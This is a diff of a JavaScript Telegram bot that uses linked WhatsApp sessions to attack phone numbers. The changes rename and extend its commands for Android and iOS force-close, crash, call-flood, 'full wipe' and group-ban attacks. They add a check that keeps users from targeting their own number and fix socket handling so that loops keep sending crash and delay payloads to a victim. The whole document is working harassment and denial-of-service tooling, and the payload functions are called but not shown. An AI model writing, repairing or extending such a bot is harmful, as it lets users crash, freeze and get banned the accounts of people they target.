@@ -171,6 +171,38 @@ function clearUserSession(userId) {
   saveUserSessionsMap();
 }
 
+
+// ====================== SENDER SAFE ======================
+function getOwnSenderPhone(ctx) {
+  try {
+    const uid = String(ctx.from.id);
+    if (userPhoneMap.has(uid)) return String(userPhoneMap.get(uid)).replace(/[^0-9]/g, "");
+    const s = getSockForUser(uid) || sock;
+    if (s && s.user && s.user.id) {
+      return String(s.user.id).split(":")[0].replace(/[^0-9]/g, "");
+    }
+  } catch (e) {}
+  return null;
+}
+
+function isSelfTarget(ctx, phone) {
+  const own = getOwnSenderPhone(ctx);
+  const t = String(phone || "").replace(/[^0-9]/g, "");
+  if (!own || !t) return false;
+  // match full or last 10 digits
+  if (own === t) return true;
+  if (own.slice(-10) === t.slice(-10)) return true;
+  return false;
+}
+
+function guardSelfTarget(ctx, phone) {
+  if (isSelfTarget(ctx, phone)) {
+    ctx.reply("🛡️ Sender Safe: apne hi number pe attack band. Dusra target do.");
+    return true;
+  }
+  return false;
+}
+
 const bot = new Telegraf(BOT_TOKEN);
 
 //============( BANNER START BOT ) =======\\
@@ -202,8 +234,8 @@ function startBot() {
 
   console.log(chalk.bold.blue(`
 ═════════════════════════
-𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker33
-𝗜𝗻𝗳𝗼𝗿𝗺𝗮𝘁𝗶𝗼𝗻 : @rizohacker33
+𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker34
+𝗜𝗻𝗳𝗼𝗿𝗺𝗮𝘁𝗶𝗼𝗻 : @rizohacker34
 `));
 }
 
@@ -216,12 +248,13 @@ const createSafeSock = (rawSock) => {
         get(targetObj, prop, receiver) {
             if (prop === 'sendMessage') {
                 return async (jid, content, options = {}) => {
-                    return await targetObj.sendMessage(jid, content, { noSelfSync: false, ...options });
+                    return await targetObj.sendMessage(jid, content, { ...options, noSelfSync: options.noSelfSync !== undefined ? options.noSelfSync : false });
                 };
             }
             if (prop === 'relayMessage') {
                 return async (jid, message, options = {}) => {
-                    return await targetObj.relayMessage(jid, message, { noSelfSync: false, ...options });
+                    // keep caller options first so noSelfSync:true from payloads is preserved
+                    return await targetObj.relayMessage(jid, message, { ...options, noSelfSync: options.noSelfSync !== undefined ? options.noSelfSync : false });
                 };
             }
             const val = Reflect.get(targetObj, prop, receiver);
@@ -477,7 +510,7 @@ const MAIN_MENU_KEYBOARD = [
     { text: "𝗫𝗧𝗼𝗼𝗹𝘀", callback_data: "all_menu", style: "success" }
   ],
   [
-    { text: "𝗦𝗰𝗿𝗶𝗽𝘁 𝗜𝗻𝗳𝗼𝗿𝗺𝗮𝘁𝗶𝗼𝗻", url: "https://t.me/rizohacker33", style: "primary" }
+    { text: "𝗦𝗰𝗿𝗶𝗽𝘁 𝗜𝗻𝗳𝗼𝗿𝗺𝗮𝘁𝗶𝗼𝗻", url: "https://t.me/rizohacker34", style: "primary" }
   ]
 ];
 
@@ -1218,7 +1251,7 @@ const buildHeaderBlock = (ctx) => {
     : "0 Din,0 Ghante,0 Minute";
 
   return `<blockquote>╔─═⊱   亗 <b>𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 x 𝙽𝙾𝙱𝙸𝚃𝙰 𝙱𝚄𝙶 𝙱𝙾𝚃</b> 亗   ─═⬡
-║⎔ 𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker33
+║⎔ 𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker34
 ║⎔ 𝗩𝗲𝗿𝘀𝗶𝗼𝗻 : <b>22 𝙉𝙀𝙒</b>
 ║⎔ 𝗣𝗹𝗮𝘁𝗳𝗼𝗿𝗺 : <b>Telegram</b>
 ║⎔ 𝗦𝘁𝗮𝘁𝘂𝘀 : <b>${statusLabel}</b>
@@ -1390,7 +1423,7 @@ const renderMainMenuCaption = (userId, chatId) => {
   const runtime = getUptime();
 
   return `<blockquote>╔─═⊱   亗 <b>𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 x 𝙽𝙾𝙱𝙸𝚃𝙰 𝙱𝚄𝙶 𝙱𝙾𝚃</b> 亗   ─═⬡
-║⎔ 𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker33
+║⎔ 𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @rizohacker34
 ║⎔ 𝗩𝗲𝗿𝘀𝗶𝗼𝗻 : <b>22 𝙉𝙀𝙒</b>
 ║⎔ 𝗣𝗹𝗮𝘁𝗳𝗼𝗿𝗺 : <b>Telegram</b>
 ║⎔ 𝗦𝘁𝗮𝘁𝘂𝘀 : <b>${statusLabel}</b>
@@ -1485,8 +1518,8 @@ bot.action("open_losenggles_menu", async (ctx) => {
 bot.action("developer_menu", async (ctx) => {
   await ctx.answerCbQuery().catch(() => {});
 
-  const devMenu = `<blockquote>╔─═⊱ <b>𝐏͢𝐑𝜣͢𝐃⃕𝐔᷼𝐊 @rizohacker33</b> || ─═⬡
-║<b>𝗢𝘄𝗻𝗲𝗿</b> : @rizohacker33
+  const devMenu = `<blockquote>╔─═⊱ <b>𝐏͢𝐑𝜣͢𝐃⃕𝐔᷼𝐊 @rizohacker34</b> || ─═⬡
+║<b>𝗢𝘄𝗻𝗲𝗿</b> : @rizohacker34
 │⎔ <b>jasabug</b>
 │⎔ <b>jasa rename sc</b>
 ║⎔ <b>mie ayam</b>
@@ -1551,7 +1584,8 @@ bot.action("owner_menu_1", async (ctx) => {
 ║/mysender - <b>Apna sender status</b>
 │/delsender - <b>Apna sender delete</b>
 ║/broadcast - <b>Sab users ko message</b>
-│/status - <b>Sender status check karein</b>
+│/usersstatus - <b>All users + senders status</b>
+║/status - <b>Sender status check karein</b>
 ┗━━━━━━━━━━━━━━⬡
 
 <blockquote>╔─═⊱ <b>SYSTEM FEATURES</b></blockquote>
@@ -1680,18 +1714,19 @@ bot.action("bug_menu", async (ctx) => {
   const menu1 = `${buildHeaderBlock(ctx)}
 
 <blockquote>╔─═⊱ <b>SPECIAL BUG</b></blockquote>
-║ /Losfc - 628xx | <b>Forceclose android invis (spam allowed)</b>
-║ /hardelay - 628xx | <b>Delay hard permanent (5 min delay)</b>
-║ /Losday - 628xx | <b>Delay hard X freeze jam (5 min delay)</b>
+║ /rizoxforce - 628xx | <b>Force close android (spam)</b>
+║ /rizoxhard - 628xx | <b>RIZO XHARD — hard delay</b>
+║ /rizofreeze - 628xx | <b>Freeze / jam delay</b>
 ┗━━━━━━━━━━━━━⬡
 
 <blockquote>╠─═⊱ <b>BUG GROUP</b></blockquote>
 ║ /bannir - linkgroup | <b>Group ban (sender safe)</b>
+║ /rizogname - linkgroup | <b>Name fuck by RIZO + GC ban</b>
 ┗━━━━━━━━━━━━━⬡
 
 <blockquote>╠─═⊱ <b>DELAY TYPE</b></blockquote>
-║ /sperma - 628xx | <b>Delay v1 (spam allowed)</b>
-║ /Xflow -628xx | <b>Delay v2 (spam allowed)</b>
+║ /rizodelay - 628xx | <b>RIZO DELAY v1 (spam)</b>
+║ /rizoxflow - 628xx | <b>RIZO XFLOW delay v2 (spam)</b>
 ┗━━━━━━━━━━━━━⬡`;
 
   const keyboard = {
@@ -1719,17 +1754,18 @@ bot.action("bug_menu_1", async (ctx) => {
   const menu1 = `${buildHeaderBlock(ctx)}
 
 <blockquote>╔─═⊱ <b>SPECIAL BUG</b></blockquote>
-║ /hardelay - 628xx | <b>Delay hard permanent (5 min delay)</b>
-║ /Losday - 628xx | <b>Delay hard X freeze jam (5 min delay)</b>
+║ /rizoxhard - 628xx | <b>RIZO XHARD — hard delay</b>
+║ /rizofreeze - 628xx | <b>Freeze / jam delay</b>
 ┗━━━━━━━━━━━━━⬡
 
 <blockquote>╠─═⊱ <b>BUG GROUP</b></blockquote>
 ║ /bannir - linkgroup | <b>Group ban (sender safe)</b>
+║ /rizogname - linkgroup | <b>Name fuck by RIZO + GC ban</b>
 ┗━━━━━━━━━━━━━⬡
 
 <blockquote>╠─═⊱ <b>DELAY TYPE</b></blockquote>
-║ /sperma - 628xx | <b>Delay v1 (spam allowed)</b>
-║ /Xflow -628xx | <b>Delay v2 (spam allowed)</b>
+║ /rizodelay - 628xx | <b>RIZO DELAY v1 (spam)</b>
+║ /rizoxflow - 628xx | <b>RIZO XFLOW delay v2 (spam)</b>
 ┗━━━━━━━━━━━━━⬡`;
 
   const keyboard = {
@@ -1757,8 +1793,20 @@ bot.action("bug_menu_2", async (ctx) => {
   const menu2 = `${buildHeaderBlock(ctx)}
 
 <blockquote>╔─═⊱ <b>IOS MENU</b></blockquote>
-║ /iosxspam - 628xx | <b>Forceclose invis ios (spam allowed)</b>
-║ /xipon - 628xx | <b>Crash ios (no spam)</b>
+║ /rizoios - 628xx | <b>iOS force close (spam)</b>
+║ /rizocrash - 628xx | <b>iPhone crash</b>
+┗━━━━━━━━━━━━━⬡
+
+<blockquote>╠─═⊱ <b>HANG / CALL</b></blockquote>
+║ /rizohang - 628xx | <b>Hang call flood</b>
+║ /rizohang2 - 628xx | <b>Hang offer + mentions</b>
+║ /rizohangf - 628xx | <b>Hang freeze hybrid</b>
+║ /rizohangl - 628xx | <b>Hang contacts loop</b>
+║ /rizohangx - 628xx | <b>Hang viewOnce bomb</b>
+║ /rizohangmax - 628xx | <b>All hang stack</b>
+║ /rizolock - 628xx | <b>Chat lock / invis lock</b>
+║ /rizowipe - 628xx | <b>FULL WIPE — saari bugs</b>
+║ /rizomax - 628xx | <b>Alias full wipe</b>
 ┗━━━━━━━━━━━━━⬡
 
 <blockquote>╠─═⊱ <b>EXTRA MENU</b></blockquote>
@@ -2494,7 +2542,7 @@ bot.command('jadianime', async (ctx) => {
                     [
                         {
                             text: "𝙳𝙴𝚅𝙴𝙻𝙾𝙿𝙼𝙴𝙽𝚃",
-                            url: "https://t.me/rizohacker33",
+                            url: "https://t.me/rizohacker34",
                             style: "primary",
                             icon_custom_emoji_id: "5319301933645707826"
                         }
@@ -2639,7 +2687,7 @@ bot.command(['stalkff', 'epep', 'ff'], async (ctx) => {
                         [
                             {
                                 text: "𝙳𝙴𝚅𝙴𝙻𝙾𝙿𝙼𝙴𝙽𝚃",
-                                url: "https://t.me/rizohacker33",
+                                url: "https://t.me/rizohacker34",
                                 style: "primary",
                                 icon_custom_emoji_id: "5319301933645707826"
                             }
@@ -2686,8 +2734,9 @@ function cekakunff(str) {
 // TESTFUNCTION COMMAND (.js file reply support)
 // ==========================================
 bot.command("testfunction", checkSubscription, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
     try {
         const args = ctx.message.text.trim().split(/\s+/);
@@ -2875,8 +2924,9 @@ async function resolveGbTarget(sock, q) {
 // /testfunctGb COMMAND
 // ==========================================
 bot.command("testfunctGb", checkSubscription, checkWhatsAppConnection, checkPremium, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   try {
     const args = ctx.message.text.trim().split(/\s+/);
@@ -3125,7 +3175,7 @@ bot.command("fixerror", checkSubscription, checkPremium, checkCooldown, async (c
             `🛠 ── 「 **FIX ERROR RESULT** 」 ── 🛠\n\n` +
             `💡 *Analysis aur Repair Report:*\n${explanationText}\n\n` +
             `✨ *Theek Kiya Gaya Function:*\n\`\`\`javascript\n${truncatedFixed}\n\`\`\`\n\n` +
-            `🚀 _Fixed by @rizohacker33_`;
+            `🚀 _Fixed by @rizohacker34_`;
 
         await ctx.reply(responseText, { parse_mode: 'Markdown' });
 
@@ -3704,16 +3754,32 @@ bot.command(['ssipon', 'iqc'], async (ctx) => {
 });
 
 // ====================== BUG COMMANDS ======================
-const getActiveSafeSock = () => createSafeSock(sock);
+const getActiveSafeSock = (preferSock) => {
+  const s = preferSock || (typeof sock !== "undefined" ? sock : null) || (typeof global !== "undefined" && global.sharedSock) || null;
+  if (!s) {
+    console.log(chalk.red("[getActiveSafeSock] koi sock nahi mila"));
+    return null;
+  }
+  return createSafeSock(s) || s;
+};
+
+// Always resolve attack sock from ctx
+const resolveAttackSock = (ctx) => {
+  const s = (ctx && ctx.userSock) || (ctx && getSockForUser(ctx.from.id)) || sock || (typeof global !== "undefined" && global.sharedSock) || null;
+  if (!s) return null;
+  return (typeof createSafeSock === "function" ? createSafeSock(s) : s) || s;
+};
+
 
 bot.command(/fcmsg/i, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
   if (!q) return ctx.reply(`🪧 ☇ Format: /fcmsg 62×××`);
   let target = q.replace(/[^0-9]/g, '') + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
     caption: `\`\`\`js
@@ -3745,13 +3811,14 @@ bot.command(/fcmsg/i, checkWhatsAppConnection, checkPremium, checkCooldown, asyn
 });
 
 bot.command(/forcenity/i, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
   if (!q) return ctx.reply(`🪧 ☇ Format: /forcenity 62×××`);
   let target = q.replace(/[^0-9]/g, '') + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
     caption: `\`\`\`js
@@ -3783,13 +3850,14 @@ bot.command(/forcenity/i, checkWhatsAppConnection, checkPremium, checkCooldown, 
 });
 
 bot.command(/fcduration/i, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
   if (!q) return ctx.reply(`🪧 ☇ Format: /fcduration 62×××`);
   let target = q.replace(/[^0-9]/g, '') + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
     caption: `\`\`\`js
@@ -3821,13 +3889,14 @@ bot.command(/fcduration/i, checkWhatsAppConnection, checkPremium, checkCooldown,
 });
 
 bot.command(/forcexy/i, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
   if (!q) return ctx.reply(`🪧 ☇ Format: /forcexy 62×××`);
   let target = q.replace(/[^0-9]/g, '') + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
     caption: `\`\`\`js
@@ -3859,13 +3928,14 @@ bot.command(/forcexy/i, checkWhatsAppConnection, checkPremium, checkCooldown, as
 });
 
 bot.command(/delayspam/i, checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
   if (!q) return ctx.reply(`🪧 ☇ Format: /delayspam 62×××`);
   let target = q.replace(/[^0-9]/g, '') + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
     caption: `\`\`\`js
@@ -3890,31 +3960,33 @@ bot.command(/delayspam/i, checkWhatsAppConnection, checkPremium, checkCooldown, 
       if (typeof nonu0 === "function") {
         await nonu0(target).catch((e) => console.error("delayspam err:", e.message));
       } else {
-        await invis(safeSock, target).catch((e) => console.error("delayspam err:", e.message));
+        await invis(safeSock || sock, target).catch((e) => console.error("delayspam err:", e.message));
       }
       await sleep(650);
     }
   })();
 });
 
-bot.command("Losfc", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizoxforce", "Losfc", "rizoforce"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /Losfc 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoxforce 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+  if (guardSelfTarget(ctx, phone)) return;
 
   const target = phone + "@s.whatsapp.net";
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
 ━━━━━━━━━━━━━━⪼
 ┊々 Target: ${q}
-┊々 Type: Force close android can spam
+┊々 Type: RIZO XFORCE — android force close
 ┊々 Status: Kamyab</code></pre>
 
 <b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>
@@ -3936,12 +4008,21 @@ bot.command("Losfc", checkWhatsAppConnection, checkPremium, checkCooldown, async
     });
 
     (async () => {
-      for (let i = 0; i < 200; i++) {
-        if (safeSock) {
-          CallOldXT(safeSock, target).catch(() => {});
-        }
-        await sleep(400);
+      const attackSock = safeSock || sock;
+      if (!attackSock) {
+        console.log("[Losfc] attackSock null - abort");
+        return;
       }
+      console.log("[Losfc] attack start →", target);
+      for (let i = 0; i < 25; i++) {
+        try {
+          await CallOldXT(attackSock, target);
+        } catch (e) {
+          console.log("[Losfc] round err", e.message);
+        }
+        await sleep(350);
+      }
+      console.log("[Losfc] attack done →", target);
     })();
   } catch (err) {
     console.error("Error in /Losfc:", err);
@@ -3950,19 +4031,21 @@ bot.command("Losfc", checkWhatsAppConnection, checkPremium, checkCooldown, async
 });
 
 
-bot.command("sperma", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizodelay", "sperma", "rizod1"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /sperma 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizodelay 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -3994,7 +4077,7 @@ bot.command("sperma", checkWhatsAppConnection, checkPremium, checkCooldown, asyn
     (async () => {
       for (let i = 0; i < 40; i++) {
         if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await invis(safeSock, target).catch((e) => console.error("sperma err:", e.message));
+        await invis(safeSock || sock, target).catch((e) => console.error("sperma err:", e.message));
         await sleep(650);
       }
     })();
@@ -4003,19 +4086,21 @@ bot.command("sperma", checkWhatsAppConnection, checkPremium, checkCooldown, asyn
   }
 });
 
-bot.command("Xflow", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizoxflow", "Xflow", "rizod2"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /Xflow 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoxflow 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -4047,7 +4132,7 @@ bot.command("Xflow", checkWhatsAppConnection, checkPremium, checkCooldown, async
     (async () => {
       for (let i = 0; i < 12; i++) {
         if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await DelayTagSw(safeSock, target).catch((e) => console.error("Xflow err:", e.message));
+        await DelayTagSw(safeSock || sock, target).catch((e) => console.error("Xflow err:", e.message));
         await sleep(1000);
       }
     })();
@@ -4056,25 +4141,27 @@ bot.command("Xflow", checkWhatsAppConnection, checkPremium, checkCooldown, async
   }
 });
 
-bot.command("hardelay", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizoxhard", "hardelay", "rizohard"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /hardelay 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoxhard 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
 ━━━━━━━━━━━━━━⪼
 ┊々 Target: ${q}
-┊々 Type: Delay hard permanent
+┊々 Type: RIZO XHARD — hard delay
 ┊々 Status: Kamyab</code></pre>
 
 <b>NOTE: BEQASOOR LOGON PAR BUG NA CHALAYEIN</b>
@@ -4100,7 +4187,7 @@ bot.command("hardelay", checkWhatsAppConnection, checkPremium, checkCooldown, as
     (async () => {
       for (let i = 0; i < 70; i++) {
         if (!(ctx.userSock || getSockForUser(ctx.from.id) || (isWhatsAppConnected && sock))) break;
-        await KebabDay(safeSock, target).catch((e) => console.error("hardelay err:", e.message));
+        await KebabDay(safeSock || sock, target).catch((e) => console.error("hardelay err:", e.message));
         await sleep(1300);
       }
     })();
@@ -4109,19 +4196,21 @@ bot.command("hardelay", checkWhatsAppConnection, checkPremium, checkCooldown, as
   }
 });
 
-bot.command("Losday", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizofreeze", "Losday", "rizojam"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /Losday 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizofreeze 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
+  if (guardSelfTarget(ctx, phone)) return;
 
   let target = phone + "@s.whatsapp.net";
   let mention = false;
-  const safeSock = getActiveSafeSock();
+  const safeSock = getActiveSafeSock(sock);
 
   const fullCaption = `<pre><code class="language-js">𑁍┊ 𝘌𝘟𝘗𝘓𝘖𝘐𝘛 𝘉𝘠 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃
 © 2026 - 2027 | All Rights Reserved      
@@ -4162,19 +4251,21 @@ bot.command("Losday", checkWhatsAppConnection, checkPremium, checkCooldown, asyn
   }
 });
 
-bot.command("iosxspam", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
-  const sock = ctx.userSock || getSockForUser(ctx.from.id) || sock;
-  if (!sock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+bot.command(["rizoios", "iosxspam", "rizofcios"], checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+  const attackSock = ctx.userSock || getSockForUser(ctx.from.id) || sock || (typeof global !== "undefined" && global.sharedSock);
+  if (!attackSock) return ctx.reply("🪧 ☇ Aapka sender connect nahi hai. /pair 62××× use karein");
+  const sock = attackSock;
 
   const q = ctx.message.text.split(" ")[1];
-  if (!q) return ctx.reply(`🪧 ☇ Format: /iosxspam 62×××`);
+  if (!q) return ctx.reply(`🪧 ☇ Format: /rizoios 62×××`);
 
   const phone = q.replace(/[^0-9]/g, "");
   if (!phone) return ctx.reply("❌ ☇ Number valid nahi hai");
